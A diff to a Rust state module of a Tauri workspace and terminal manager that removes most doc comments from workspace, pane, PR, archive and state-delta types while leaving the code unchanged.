@@ -14,16 +14,6 @@ const MAX_NOTIFICATIONS: usize = 500;
 #[serde(rename_all = "snake_case")]
 pub enum WorkspaceType {
     Standard,
-    /// The Home singleton is being retired across the Stage A→E
-    /// rework. Stage B keeps the variant intact (code paths like
-    /// `get_or_create_home_workspace` still construct it). Stage E
-    /// deletes it and, in the SAME commit, adds `#[serde(alias =
-    /// "home")]` on `Standard` so legacy SQLite rows continue to
-    /// deserialise. Adding the alias now would collide with this
-    /// variant and trigger a `serde_derive`-emitted
-    /// `unreachable_patterns` warning that neither enum- nor
-    /// variant-level `#[allow]` silences — so the alias work is
-    /// deferred to Stage E.
     Home,
     /// Compatibility sink for workspace kinds retired from persisted layouts.
     /// Startup strips these workspaces before exposing state to the app.
@@ -57,8 +47,6 @@ pub struct TabSnapshot {
     pub icon: Option<String>,
 }
 
-/// Debounces disk persistence so that rapid state changes (e.g. drag-swap +
-/// multiple resize events) only result in a single write after a quiet period.
 struct PersistDebouncer {
     closed: AtomicBool,
     pending: Arc<AtomicBool>,
@@ -66,9 +54,6 @@ struct PersistDebouncer {
     write_lock: Arc<Mutex<()>>,
 }
 
-/// Resolve current state only under the writer gate. An emitted snapshot can
-/// predate a synchronous import save even if it is queued after that save.
-/// Keeping only lazy work prevents a delayed emit from overwriting newer panes.
 enum PendingPersist {
     Lazy(Box<dyn Fn() -> AppStateSnapshot + Send>),
 }
@@ -100,7 +85,6 @@ impl PersistDebouncer {
             *guard = Some(pending);
         }
 
-        // If a background task is already running, nothing more to do.
         if self.pending.swap(true, Ordering::AcqRel) {
             return;
         }
@@ -110,13 +94,9 @@ impl PersistDebouncer {
         let write_lock = Arc::clone(&self.write_lock);
 
         std::thread::spawn(move || {
-            // Wait for the quiet period before writing.
             std::thread::sleep(Duration::from_millis(500));
 
             let _write_guard = write_lock.lock().unwrap();
-            // Take the snapshot and clear the flag while still holding the
-            // mutex. This ensures no second worker can slip through the
-            // pending.swap guard between the flag clear and the file write.
             let snapshot = {
                 let mut guard = last_snapshot.lock().unwrap();
                 pending.store(false, Ordering::Release);
@@ -139,8 +119,6 @@ impl PersistDebouncer {
     }
 }
 
-/// Schedule a persist for a mutation that produced no snapshot of its own —
-/// the store is cloned once, at flush time, off the mutating thread.
 pub(crate) fn schedule_persist_current<R: tauri::Runtime>(app: &AppHandle<R>) {
     let app = app.clone();
     persist_debouncer().schedule_pending(PendingPersist::Lazy(Box::new(move || {
@@ -161,15 +139,12 @@ pub(crate) enum LayoutCloseIntent {
     ConsumedArchive { workspace_id: String, archive_id: String },
 }
 
-/// Older archive journal payloads are the flattened entry alone.
 #[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
 pub(crate) struct PendingArchive {
     #[serde(flatten)]
     pub(crate) entry: ArchivedWorkspaceSnapshot,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub(crate) restored_workspace_id: Option<String>,
-    // Only these conversations followed this unarchive. The replacement can
-    // already own other Hermes chats in exactly the same checkout.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub(crate) hermes_thread_ids: Option<Vec<String>>,
 }
@@ -194,8 +169,6 @@ fn persist_debouncer() -> &'static PersistDebouncer {
     PERSIST_DEBOUNCER.get_or_init(PersistDebouncer::new)
 }
 
-/// Keep a layout removal out of an already queued save until the terminal
-/// close records have been written. Run process teardown after releasing it.
 pub(crate) fn with_terminal_close_layout_lock<T, E: From<String>>(
     close: impl FnOnce() -> Result<T, E>,
 ) -> Result<T, E> {
@@ -205,8 +178,6 @@ pub(crate) fn with_terminal_close_layout_lock<T, E: From<String>>(
     close()
 }
 
-/// Synchronously persist the current app state. Called on app close to
-/// ensure the debounced write completes before the process exits.
 pub fn flush_persisted_state(store: &AppStateStore) -> Result<(), String> {
     let debouncer = persist_debouncer();
     let _write_guard = debouncer.write_lock.lock().unwrap();
@@ -216,7 +187,6 @@ pub fn flush_persisted_state(store: &AppStateStore) -> Result<(), String> {
     save_persisted_state(&snapshot)
 }
 
-/// Seal layout persistence before handing ownership to a new process.
 pub(crate) fn finish_layout_persistence(store: &AppStateStore) -> Result<(), String> {
     let debouncer = persist_debouncer();
     {
@@ -225,8 +195,6 @@ pub(crate) fn finish_layout_persistence(store: &AppStateStore) -> Result<(), Str
         debouncer.closed.store(true, Ordering::Release);
         pending.take();
     }
-    // A writer that already took its snapshot owns this gate until its
-    // save finishes. Wait for it before saving the final state.
     let _write_guard = debouncer.write_lock.lock().unwrap();
     save_persisted_state(&store.snapshot())
 }
@@ -248,7 +216,6 @@ pub(crate) fn persist_pending_layout_closes<R: tauri::Runtime>(
     });
 }
 
-/// Commit the full removal before retiring its durable intent.
 pub(crate) fn persist_layout_closes(
     store: &AppStateStore,
     db: &crate::database::DatabaseStore,
@@ -271,12 +238,9 @@ pub(crate) fn persist_layout_closes(
         }
         return Err(error);
     }
-    // A restored backup may still contain the closed pane, tab, or workspace.
     db.settle_layout_closes(intents, &snapshot, !layout_recovery_pending())
 }
 
-/// Keep the old-to-new binding until layout.json no longer names the old
-/// session. A closed successor can leave both identities absent.
 #[cfg(unix)]
 pub(crate) fn persist_terminal_replacements(
     store: &AppStateStore,
@@ -310,7 +274,6 @@ pub(crate) fn persist_terminal_replacements(
         }
         return Err(error);
     }
-    // The backup can still reference the old session after the fallback was saved.
     if layout_recovery_pending() {
         return Ok(());
     }
@@ -318,8 +281,6 @@ pub(crate) fn persist_terminal_replacements(
     if retained.unreadable {
         return Ok(());
     }
-    // A live restart hands us only its newest edge. Older journal rows can
-    // connect that edge to a session in a saved recovery layout.
     let protected = if retained.is_empty() {
         HashSet::new()
     } else {
@@ -361,13 +322,6 @@ pub enum WorkspacePresetLayout {
     Six,
     Eight,
     ShellBrowser,
-    /// No surfaces, no tabs, no terminal sessions — an "empty shell"
-    /// workspace whose panes are populated later by the caller
-    /// (e.g. `agent_chat_create_pane` after an inline worktree
-    /// creation). Matches the shape of
-    /// [`create_empty_workspace_at_path`]; differs from it only in
-    /// that the workspace also carries worktree metadata set by the
-    /// bundled `create_worktree_workspace` command.
     Empty,
 }
 
@@ -410,12 +364,8 @@ pub enum TerminalSessionState {
 #[derive(Debug, Clone, Serialize, Deserialize)]
 pub struct TerminalSessionSnapshot {
     pub session_id: SessionId,
-    /// In-memory provenance for an ID minted in this app process and never
-    /// admitted to the daemon. Restored layouts cannot prove this.
     #[serde(skip)]
     pub(crate) daemon_unused: bool,
-    /// Saved scrollback can still name the legacy session this pane replaced.
-    /// Only restore metadata may use this identity.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub(crate) restore_predecessor_session_id: Option<String>,
     pub title: String,
@@ -426,19 +376,12 @@ pub struct TerminalSessionSnapshot {
     pub state: TerminalSessionState,
     pub last_message: Option<String>,
     pub exit_code: Option<u32>,
-    /// The command that was written to this terminal (e.g. from a preset).
-    /// Used by the session adapter system for resume detection.
     #[serde(default)]
     pub original_command: Option<String>,
-    /// Adapter-captured metadata (e.g. Claude session UUID from hooks).
-    /// Written immediately when hooks fire, so each pane has its own data.
     #[serde(default)]
     pub adapter_captures: std::collections::HashMap<String, String>,
 }
 
-/// Minimal immutable workspace input for PTY hydration. This deliberately
-/// excludes surfaces, tabs, browser state, git counters, notifications, and
-/// every other domain that made the old per-pane `snapshot()` clone expensive.
 #[derive(Debug, Clone)]
 pub struct PtyHydrationWorkspace {
     pub workspace_id: String,
@@ -454,7 +397,6 @@ pub struct PtyHydrationWorkspace {
     pub attach_only: bool,
 }
 
-/// Minimal immutable session input for one PTY spawn/reattach.
 #[derive(Debug, Clone)]
 pub struct PtyHydrationSession {
     pub session_id: String,
@@ -492,56 +434,24 @@ pub struct BrowserSessionSnapshot {
 pub struct AgentBrowserSession {
     pub session_id: String,
     pub workspace_id: WorkspaceId,
-    /// Stable CLI --session name derived from workspace_id.
     pub cli_session_name: String,
-    /// WebSocket stream URL (ws://localhost:9223 in this phase).
     pub stream_url: String,
     pub current_url: Option<String>,
     pub is_active: bool,
-    /// Attached pane (None when detached after pane close).
     pub pane_id: Option<PaneId>,
-    /// BrowserSessionSnapshot link (None when detached).
     pub browser_id: Option<BrowserId>,
-    /// Set when user explicitly closes the agent's browser pane.
-    /// Prevents auto-recreation until user manually reopens.
     #[serde(default)]
     pub user_dismissed: bool,
-    /// The session is hosted by the right-panel deck's `browser` pane
-    /// rather than by a node in the workspace pane tree.
-    ///
-    /// The deck lives entirely in the frontend, so there is no `PaneId`
-    /// to record — but for every purpose that `pane_id` serves (the
-    /// agent must not spawn a second surface; the background chip /
-    /// peek overlay must stop offering to reveal a browser the user can
-    /// already see) a docked session behaves exactly like an attached
-    /// one. Read both through [`AgentBrowserSession::is_surfaced`]
-    /// rather than testing `pane_id` alone.
-    ///
-    /// Mutually exclusive with `pane_id` by construction: docking closes
-    /// the tree pane, and `attach_agent_browser_to_pane` clears this —
-    /// one session, one visible surface.
     #[serde(default)]
     pub right_panel_docked: bool,
 }
 
 impl AgentBrowserSession {
-    /// Whether the user already has a visible surface for this browser —
-    /// a workspace pane-tree node *or* the right-panel deck's browser pane.
     pub fn is_surfaced(&self) -> bool {
         self.pane_id.is_some() || self.right_panel_docked
     }
 }
 
-/// What an agent pane is doing right now, as every status surface renders it.
-///
-/// Priority ladder (shared verbatim with `src/lib/pane-status.ts`):
-/// `Permission > Working > Monitoring > Review > Idle`.
-///
-/// [`PaneStatus::Monitoring`] is the calm one: the agent finished its
-/// deliverable but is still babysitting something in the background — a CI
-/// run, a dev server, a PR poll. It outranks `Review` because a workspace with
-/// a live watch loop is still *doing* something, and it sits below `Working`
-/// because nobody needs to look at it. Nothing about it animates.
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
 #[serde(rename_all = "snake_case")]
 pub enum PaneStatus {
@@ -560,10 +470,6 @@ pub enum NotificationLevel {
 }
 
 impl NotificationLevel {
-    /// Parse a level string as sent by the `notify` control command / MCP tool
-    /// (schema: "info" | "attention" | "error"). "info" → Info; "attention",
-    /// "error", and anything unrecognized → Attention (the most severe level
-    /// the enum exposes — there is no dedicated Error variant).
     pub fn from_str_or_attention(s: &str) -> Self {
         match s {
             "info" => NotificationLevel::Info,
@@ -597,24 +503,13 @@ pub enum PaneNodeSnapshot {
         browser_id: BrowserId,
         title: String,
     },
-    /// Agent-chat pane. Feature-flagged behind
-    /// [`FeatureFlags::enable_agent_chat`](crate::observability::FeatureFlags::enable_agent_chat);
-    /// the stub renderer only shows a placeholder while the chat UI lands
-    /// in a follow-up task.
     AgentChat {
         pane_id: PaneId,
         title: String,
-        /// Thread identifier when a chat session has been started.
-        /// `None` on a freshly-created pane that has not yet been bound
-        /// to a session.
         #[serde(default)]
         thread_id: Option<String>,
-        /// Provider family selected for this thread. `None` until the
-        /// user picks one (or a default is applied in Step 3).
         #[serde(default)]
         provider: Option<crate::agent_provider::ProviderKind>,
-        /// Working directory the thread should act on. `None` falls back
-        /// to the workspace cwd at render time.
         #[serde(default)]
         cwd: Option<String>,
     },
@@ -634,35 +529,15 @@ pub struct SurfaceSnapshot {
     pub active_pane_id: PaneId,
 }
 
-/// One pull request a workspace owns.
-///
-/// A workspace produces a *set* of PRs, not one: an agent given a multi-part
-/// plan routinely splits it into a branch and a PR per concern, and every one
-/// of those PRs is the workspace's own work. The flat `pr_*` scalars below
-/// name only the primary of that set and cannot represent the rest, so the
-/// set lives here and the scalars are derived from its head.
-///
-/// Snapshot-local and re-derived on every poll, like the other git fields;
-/// never synced across devices. Additive — old persisted state reads as an
-/// empty vector, which the frontend treats as "fall back to the scalars".
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
 pub struct WorkspacePr {
     pub number: u32,
-    /// Display state, already collapsed by `PullRequestInfo::display_state`
-    /// so `DRAFT` is a state here rather than a separate flag.
     pub state: String,
     pub url: String,
     pub head_branch: Option<String>,
-    /// The branch this PR merges into. Stored — unlike on the scalars, where
-    /// it is fetched and dropped — because it is what makes a stack legible:
-    /// a PR whose base is another PR's head is stacked on it.
     pub base_branch: Option<String>,
-    /// How this PR was attributed to the workspace, which decides whether
-    /// lifecycle rules may act on it. `None` only on state persisted before
-    /// the field existed, read by the frontend as the old single-PR rules.
     #[serde(default)]
     pub source: Option<crate::github::PrSource>,
-    /// Branch checked out when worktree ownership was resolved.
     #[serde(default)]
     pub checkout_branch: Option<String>,
 }
@@ -673,14 +548,6 @@ pub struct WorkspaceSnapshot {
     pub title: String,
     pub workspace_type: WorkspaceType,
     pub cwd: String,
-    /// Whether this workspace's directory is inside a git repository
-    /// (`find_git_root` resolves). Non-git folders are first-class:
-    /// they run in plain-directory mode (no worktrees, no diffs, no
-    /// checkpoints) and the UI offers an explicit "Initialize Git"
-    /// action instead of hiding everything silently. Stamped by
-    /// `populate_git_info` alongside the other git fields. Additive;
-    /// old persisted snapshots deserialize as `true` (optimistic, like
-    /// the pre-field behavior) and are corrected on the first refresh.
     #[serde(default = "default_true")]
     pub is_git: bool,
     pub git_branch: Option<String>,
@@ -700,35 +567,12 @@ pub struct WorkspaceSnapshot {
     pub worktree_path: Option<String>,
     #[serde(default)]
     pub project_root: Option<String>,
-    /// Stable, deterministic project identity — `UUIDv5(canonical git
-    /// remote ?? project_root)`, see `crate::project_identity`. Stamped
-    /// at create time (when `project_root` is set). Shared by a repo's
-    /// main checkout and its worktrees, and identical on every device
-    /// that has the same repo. Additive; old persisted state
-    /// deserializes as `None`.
     #[serde(default)]
     pub project_uid: Option<String>,
-    /// `"main"` (repo root checkout) | `"worktree"` (per-branch git
-    /// worktree). Derived from `worktree_path` at create time.
     #[serde(default)]
     pub workspace_kind: Option<String>,
-    /// True when this workspace is the repo's protected default-branch
-    /// root checkout — the genuine main checkout (not a linked worktree,
-    /// not a bare repo, and not a divergent full copy under
-    /// `~/.codemux/worktrees/`) on its default branch. The overview must
-    /// not let a protected workspace be deleted like a disposable
-    /// worktree. Stamped at create time (and backfilled at boot) by
-    /// `crate::git::is_protected_repo_root`. Additive; old persisted
-    /// state deserializes as `false`.
     #[serde(default)]
     pub protected: bool,
-    /// True when this workspace's checkout is a *divergent full copy* of
-    /// a repo (its own `.git` object store) living in the worktrees tree
-    /// — the legacy artifact of the old default-branch push/pull. It is
-    /// NOT linked to the real repo's history and will drift from it. The
-    /// overview surfaces a warning so the user can re-pull cleanly. New
-    /// adoptions land repo roots under `~/.codemux/projects/` and never
-    /// produce this. Additive; old snapshots read as `false`.
     #[serde(default)]
     pub divergent_copy: bool,
     #[serde(default)]
@@ -737,63 +581,18 @@ pub struct WorkspaceSnapshot {
     pub pr_state: Option<String>,
     #[serde(default)]
     pub pr_url: Option<String>,
-    /// Head branch of the associated PR, as GitHub reports it.
-    ///
-    /// Normally this equals `git_branch`. It differs when the association
-    /// came from the sidebar's badge-only fallback — a PR opened from a
-    /// branch this worktree checked out recently and then left (an agent
-    /// that branched off, pushed, opened a PR, and checked the worktree
-    /// back). That badge is worth showing; the *conclusions* drawn from a
-    /// PR are not, so the sidebar's PR-completion auto-settle requires this
-    /// to match the checked-out branch. A side branch merging says nothing
-    /// about whether this workspace's own work is finished.
-    ///
-    /// Snapshot-local, like the other derived git fields: it is re-derived
-    /// on every poll from the checkout in front of us and is never synced
-    /// across devices. Additive — old persisted state reads as `None`,
-    /// which the frontend treats as the pre-field (matching) case.
     #[serde(default)]
     pub pr_head_branch: Option<String>,
-    /// Every PR this workspace owns, primary first.
-    ///
-    /// The `pr_*` scalars above are this list's head, kept as separate fields
-    /// because every existing workspace-scoped surface reads them. An empty
-    /// list means "no PRs found", not "not looked up yet" — the pollers clear
-    /// and rewrite it wholesale, on the same Write/Clear/Preserve contract as
-    /// the scalars.
     #[serde(default)]
     pub prs: Vec<WorkspacePr>,
-    /// Branch this worktree was created from (the explicit base, or the
-    /// repo's checked-out branch when none was given). Recorded once at
-    /// create time; `None` for checkouts of an existing branch and for
-    /// workspaces created before this field existed. Additive.
     #[serde(default)]
     pub base_branch: Option<String>,
-    /// Which hosting product this checkout's remotes point at
-    /// (`"github"`, `"gitlab"`, …), as classified by
-    /// `crate::git_provider::detect_provider`. `None` means no remote,
-    /// or a host nothing recognises — never "not checked yet in a way
-    /// the UI should distinguish".
-    ///
-    /// Snapshot-local and re-derived by the pollers alongside the PR
-    /// pill, exactly like the other derived git fields; it is never
-    /// synced across devices. Additive — old persisted state reads as
-    /// `None`, which the frontend treats as GitHub wording for back-compat.
     #[serde(default)]
     pub provider_kind: Option<String>,
     #[serde(default)]
     pub linked_issue: Option<crate::github::LinkedIssue>,
-    /// When true, agent-completion desktop notifications for panes in this
-    /// workspace are suppressed. Only the OS popup is gated — the status
-    /// pills (working spinner, review/permission dots) are unaffected.
     #[serde(default)]
     pub notifications_muted: bool,
-    /// Ms epoch when the user pinned this workspace to the top of the
-    /// workspace inbox. A pin is a visibility override: the frontend renders
-    /// the workspace in the pinned block even when its persisted inbox
-    /// lifecycle would otherwise classify it as snoozed or settled. Clearing
-    /// the pin reveals that underlying lifecycle again. Additive; old layouts
-    /// deserialize as `None`.
     #[serde(default)]
     pub pinned_at: Option<i64>,
     #[serde(default)]
@@ -802,91 +601,20 @@ pub struct WorkspaceSnapshot {
     pub active_tab_id: String,
     pub active_surface_id: SurfaceId,
     pub surfaces: Vec<SurfaceSnapshot>,
-    /// Which host this workspace runs on. `None` means local (this
-    /// device). When set, refers to a row id in the local `hosts`
-    /// table (the SQLite primary key, not the cloud server_id, so
-    /// reassignment after sync just bumps the row's `server_id`
-    /// without breaking workspace references).
-    ///
-    /// Added in step 2b of the cloud-push series. Strictly additive —
-    /// existing persisted workspaces deserialize as `None` thanks to
-    /// `#[serde(default)]`, and all today-shipping code paths treat
-    /// `None` as "local" exactly as before.
     #[serde(default)]
     pub host_id: Option<i64>,
-    /// The actual working directory of this workspace **on its host**.
-    /// `None` for ordinary local workspaces and for pushed workspaces
-    /// (which land at a deterministic `conventional_remote_path`). It is
-    /// set for "open on host" / attach-in-place workspaces, where the
-    /// host directory was discovered by the inventory poller and lives at
-    /// an arbitrary path the desktop can't reconstruct. When set, the
-    /// daemon-backed terminal spawns into this exact path on the remote
-    /// instead of the reconstructed conventional path. Additive; old
-    /// snapshots deserialize as `None`.
     #[serde(default)]
     pub remote_cwd: Option<String>,
-    /// The project's checkout **on its host** for an attach-in-place
-    /// workspace. Terminal and agent env name it as the project root there
-    /// (falling back to `remote_cwd`) instead of `project_root`, which for
-    /// a thread started on a device stays this computer's path so the
-    /// sidebar groups it with the local project. `None` elsewhere.
-    /// Additive; old snapshots deserialize as `None`.
     #[serde(default)]
     pub remote_root: Option<String>,
-    /// True when this workspace is operated **in place on its host with no
-    /// local copy of the files**. Created by `workspace_open_on_host`. The
-    /// `cwd`/`worktree_path` are host paths that do not exist on this
-    /// device, so local-filesystem work (git info, worktree deletion,
-    /// re-push) is skipped and the only teardown is a detach
-    /// (`close_workspace` — never `close_workspace_with_worktree`), which
-    /// leaves the host process running. Additive; old snapshots
-    /// deserialize as `false`.
     #[serde(default)]
     pub attach_only: bool,
-    /// Persisted import-shell provenance, independent of mutable host metadata
-    /// and pane bindings. Only import/recovery sets true; opening an ordinary
-    /// live workspace sets false, even at a shared CWD. Tab selection never
-    /// clears it. None denotes a layout written before this field existed.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub imported_snapshot_only: Option<bool>,
-    /// Ms epoch of the last time an agent in this workspace genuinely did
-    /// something — stamped when any of its panes transitions to a
-    /// non-idle status (working / waiting on permission / finished
-    /// review), and at create time.
-    ///
-    /// It is deliberately backend-owned and persisted: the sidebar's
-    /// idle sweep decides whether to hide a workspace after N days of
-    /// silence, and a stamp invented by the frontend the first time it
-    /// laid eyes on a workspace resets that clock on every reinstall and
-    /// throws away the real history it is supposed to be measuring.
-    ///
-    /// Workspaces persisted before this field existed get a one-time
-    /// boot backfill (`backfill_workspace_activity`); `None` survives
-    /// only when nothing on disk can date the checkout, and the frontend
-    /// reads `None` as "unknown" and refuses to sweep on it. Additive;
-    /// old persisted state deserializes as `None`.
     #[serde(default)]
     pub last_active_at: Option<i64>,
-    /// Ms epoch of the last time the user had this workspace focused.
-    /// Stamped on both edges of a switch — when the workspace becomes
-    /// active, and again when the user switches away from it, since a
-    /// visit that ends now is a visit that lasted until now. Stamping
-    /// only the entry edge would mark work the user watched finish as
-    /// unread the moment they leave it.
-    ///
-    /// Kept apart from `last_active_at` on purpose — looking at a
-    /// workspace is not the agent working in it, so collapsing the two
-    /// would let a glance keep dead work permanently unswept. Additive;
-    /// old persisted state deserializes as `None`.
     #[serde(default)]
     pub last_visited_at: Option<i64>,
-    /// The workspace whose chat started this one: set when the user starts
-    /// one of an agent's suggested follow-up tasks, which runs as its own
-    /// workspace on a git worktree branched from that workspace's commit.
-    /// The sidebar links the child back ("from <parent>") and nests it under
-    /// the parent. May name a workspace that has since closed. Persisted and
-    /// kept across archive/restore; not synced. Additive; old snapshots
-    /// deserialize as `None`.
     #[serde(default)]
     pub parent_workspace_id: Option<String>,
 }
@@ -898,8 +626,6 @@ impl WorkspaceSnapshot {
             && !self.surfaces.is_empty()
         {
             let surface_id = self.surfaces[0].surface_id.clone();
-            // A close can be journaled before the migrated layout is saved.
-            // Derive the tab ID from the persisted surface so replay can find it.
             let tab_id = format!("legacy-tab-{}", surface_id.0);
             self.tabs.push(TabSnapshot {
                 tab_id: tab_id.clone(),
@@ -913,23 +639,14 @@ impl WorkspaceSnapshot {
         }
     }
 
-    /// A workspace started for an agent's chat: it borrows the folder of
-    /// the workspace it came from and owns no files.
     pub fn is_chat_child(&self) -> bool {
         self.parent_workspace_id.is_some() && self.worktree_path.is_none()
     }
 
-    /// Operated in place on a remote host: its folders are host paths, so
-    /// they say nothing about this computer's files, even when spelled like
-    /// a local checkout.
     pub fn is_remote_only(&self) -> bool {
         self.attach_only && !self.is_local_import_snapshot_only()
     }
 
-    /// Legacy import shells were the only attach-only workspaces without a
-    /// host id or remote cwd. Remote attach-in-place shells retain remote_cwd
-    /// even on host reassignment. New layouts use explicit provenance so host
-    /// or pane metadata changes cannot silently grant checkout write intent.
     pub fn is_local_import_snapshot_only(&self) -> bool {
         self.imported_snapshot_only
             .unwrap_or(self.attach_only && self.host_id.is_none() && self.remote_cwd.is_none())
@@ -949,14 +666,7 @@ impl WorkspaceSnapshot {
 /// additive-field convention used across the snapshot types.
 #[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
 pub struct ArchivedWorkspaceSnapshot {
-    /// Identity of the archive entry itself (fresh UUID at archive
-    /// time). The original workspace id is NOT reused because a
-    /// restore creates a brand-new workspace — keeping the ids apart
-    /// prevents stale frontend references from resolving to the entry.
     pub archive_id: String,
-    /// The id the workspace had when it was archived. Informational
-    /// only (e.g. for correlating logs); never looked up against live
-    /// state.
     pub workspace_id: String,
     pub title: String,
     pub cwd: String,
@@ -972,22 +682,15 @@ pub struct ArchivedWorkspaceSnapshot {
     pub git_branch: Option<String>,
     #[serde(default)]
     pub protected: bool,
-    /// Optimistic default mirrors `WorkspaceSnapshot::is_git` — see the
-    /// rationale on that field.
     #[serde(default = "default_true")]
     pub is_git: bool,
-    /// Preserve the workspace's pin across non-destructive archive/restore.
     #[serde(default)]
     pub pinned_at: Option<i64>,
-    /// `WorkspaceSnapshot::parent_workspace_id`, restored with the workspace.
     #[serde(default)]
     pub parent_workspace_id: Option<String>,
-    /// Unix seconds at archive time. Lets the frontend sort the archive
-    /// list by recency without a separate timestamp store.
     pub archived_at: u64,
 }
 
-/// Fields of a workspace created for an agent-started chat.
 struct ChatChildWorkspace {
     parent_workspace_id: Option<String>,
     title: String,
@@ -1003,7 +706,6 @@ struct ChatChildWorkspace {
     imported_snapshot_only: Option<bool>,
 }
 
-/// Checkouts whose files are being removed, one entry per fence.
 static REMOVING_CHECKOUTS: Mutex<Vec<PathBuf>> = Mutex::new(Vec::new());
 
 fn checkout_being_removed(path: &Path) -> bool {
@@ -1014,7 +716,6 @@ fn checkout_being_removed(path: &Path) -> bool {
         .any(|root| crate::workspace_paths::path_within(path, root))
 }
 
-/// See [`AppStateStore::fence_checkout_removal`].
 pub struct CheckoutRemovalFence(PathBuf);
 
 impl Drop for CheckoutRemovalFence {
@@ -1026,16 +727,10 @@ impl Drop for CheckoutRemovalFence {
     }
 }
 
-/// An archive entry for a chat child workspace: no worktree of its own, and
-/// a parent. Several can share one folder, so the folder is not its identity.
 pub fn is_chat_child_entry(entry: &ArchivedWorkspaceSnapshot) -> bool {
     entry.worktree_path.is_none() && entry.parent_workspace_id.is_some()
 }
 
-/// Copy the archive-relevant fields out of a live workspace. Pure —
-/// callers decide when to add the result to state (specifically AFTER
-/// the close path succeeded, so a failed teardown never leaves a
-/// phantom archive entry).
 pub fn build_archive_entry(ws: &WorkspaceSnapshot) -> ArchivedWorkspaceSnapshot {
     ArchivedWorkspaceSnapshot {
         archive_id: uuid::Uuid::now_v7().to_string(),
@@ -1072,8 +767,6 @@ pub struct CodemuxConfigSnapshot {
     pub default_shell: Option<String>,
     pub theme_source: String,
     pub linux_first: bool,
-    /// Unused. The synced `notifications.sound_enabled` setting decides;
-    /// kept because older peers still require it in synced snapshots.
     pub notification_sound_enabled: bool,
     #[serde(default = "default_true")]
     pub ai_commit_message_enabled: bool,
@@ -1106,18 +799,10 @@ pub struct PortInfoSnapshot {
     pub process_name: String,
     pub workspace_id: Option<String>,
     pub label: Option<String>,
-    /// Discovery source: `None` = OS-level scan, `Some("docker")` = a
-    /// published container port. Drives the dedicated "Docker" group in the
-    /// ports UI. `#[serde(default)]` keeps older persisted snapshots loadable.
     #[serde(default)]
     pub source: Option<String>,
 }
 
-/// The git-metadata subset of [`WorkspaceSnapshot`] carried by
-/// [`AppStateDelta::WorkspaceGit`]. Exactly the fields
-/// [`AppStateStore::update_workspace_git_info`] writes — nothing else from the
-/// workspace travels on this domain, so a delta can never move selection,
-/// focus or PR state.
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
 pub struct WorkspaceGitDelta {
     pub is_git: bool,
@@ -1129,17 +814,6 @@ pub struct WorkspaceGitDelta {
     pub git_changed_files: u32,
 }
 
-/// One domain-scoped change to the app state, small enough that a steady-state
-/// metadata refresh no longer ships (and re-parses) the whole world.
-///
-/// Deltas ride the SAME revision counter as [`AppStateSnapshot`], so the
-/// renderer sees one totally ordered stream: a delta at revision N reflects the
-/// state at N, and a snapshot at N supersedes every delta at or below N.
-/// Deliberately narrow — no *background* variant carries `active_workspace_id`,
-/// so a background delta can never clobber the optimistic selection. The one
-/// variant that does move it, [`Self::ActiveWorkspace`], is only ever produced
-/// by a user-initiated activation, and it is the confirmation the optimistic
-/// selection is waiting for.
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq)]
 #[serde(tag = "domain", rename_all = "snake_case")]
 pub enum AppStateDelta {
@@ -1152,7 +826,6 @@ pub enum AppStateDelta {
     },
     PaneStatus {
         pane_id: String,
-        /// `None` clears the pane's entry (the map only stores non-idle panes).
         status: Option<PaneStatus>,
     },
     /// A workspace switch. Carries exactly what
@@ -1162,47 +835,29 @@ pub enum AppStateDelta {
     /// mirrored by `ActiveWorkspaceDelta` in `src/tauri/types.ts` and consumed
     /// by `applyActiveWorkspaceDelta` in `src/stores/app-store.ts`.
     ActiveWorkspace {
-        /// The new `active_workspace_id`.
         workspace_id: String,
-        /// The `active_workspace_id` before the switch; `None` when nothing
-        /// was active. Equal to `workspace_id` on a re-activation.
         previous_workspace_id: Option<String>,
-        /// The incoming workspace's fresh `last_visited_at` stamp. Its
-        /// `notification_count` is also cleared and its notifications
-        /// marked read — implied by the domain, not carried.
         last_visited_at: i64,
-        /// The outgoing workspace's `last_visited_at` stamp, when there was
-        /// one and it still exists (leaving counts as having seen it).
         previous_last_visited_at: Option<i64>,
-        /// Panes whose `Review` status the switch removed from
-        /// `pane_statuses` (the incoming workspace's active surface).
         cleared_review_pane_ids: Vec<String>,
     },
 }
 
-/// A delta plus the revision it reflects — the `app-state-delta` payload.
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq)]
 pub struct RevisionedDelta {
     pub revision: u64,
-    /// The backend process that stamped `revision` — see [`instance_token`].
-    /// `#[serde(default)]` for older peers, where an empty token reads as
-    /// "unstamped" and leaves the renderer's baseline alone.
     #[serde(default)]
     pub instance: String,
     pub delta: AppStateDelta,
 }
 
-/// Event carrying a single [`RevisionedDelta`].
 pub const APP_STATE_DELTA_EVENT: &str = "app-state-delta";
 
-/// Event carrying only the current revision counter — the resync safety net.
 pub const APP_STATE_REVISION_EVENT: &str = "app-state-revision";
 
-/// Payload of [`APP_STATE_REVISION_EVENT`].
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
 pub struct RevisionHeartbeat {
     pub revision: u64,
-    /// The backend process that owns `revision` — see [`instance_token`].
     #[serde(default)]
     pub instance: String,
 }
@@ -1218,13 +873,6 @@ pub struct AppStateSnapshot {
     /// persisted before this field loadable, and 0 reads as "unrevisioned".
     #[serde(default)]
     pub snapshot_revision: u64,
-    /// The backend process that stamped `snapshot_revision` — see
-    /// [`instance_token`]. `snapshot_revision` restarts at 0 on every launch,
-    /// so a revision number is only comparable against another from the SAME
-    /// instance; this field is what makes that comparison well-defined for a
-    /// web-remote client that outlives the backend. Zeroed alongside the
-    /// revision in [`AppStateStore::persistable_snapshot`], and empty on an
-    /// older backend, which both read as "unstamped".
     #[serde(default)]
     pub snapshot_instance: String,
     pub active_workspace_id: WorkspaceId,
@@ -1236,58 +884,30 @@ pub struct AppStateSnapshot {
     pub notifications: Vec<NotificationSnapshot>,
     #[serde(default)]
     pub detected_ports: Vec<PortInfoSnapshot>,
-    /// Per-pane agent status (pane_id → status). Only non-idle entries are stored.
-    ///
